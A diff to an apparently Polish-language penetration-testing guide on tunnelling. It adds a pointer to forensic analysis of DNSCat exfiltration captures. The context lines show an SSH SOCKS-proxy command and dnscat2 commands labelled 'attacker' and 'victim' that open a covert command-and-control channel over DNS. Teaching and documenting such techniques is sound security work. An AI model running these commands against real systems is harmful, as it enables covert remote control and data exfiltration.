@@ -676,6 +676,8 @@ ssh <user>@1.1.1.2 -C -c blowfish-cbc,arcfour -o CompressionLevel=9 -D 1080
 
 Dnscat2 ustanawia szyfrowany kanał dowodzenia i kontroli przez DNS; polecenia serwera i klienta poniżej odpowiadają udokumentowanemu sposobowi użycia.<sup>[[32]](#references)</sup>
 
+Jeśli natomiast masz przechwycony ruch związany z **ekfiltracją przez niezaszyfrowany DNSCat**, zobacz [dekodowanie pliku PCAP DNSCat i odzyskiwanie strumienia](../generic-methodologies-and-resources/basic-forensic-methodology/pcap-inspection/dnscat-exfiltration.md). Ten proces analizy kryminalistycznej ma inne wymagania wstępne niż konfiguracja szyfrowanego tunelu.
+
 ```bash
 attacker> ruby ./dnscat2.rb tunneldomain.com
 victim> ./dnscat2 tunneldomain.com
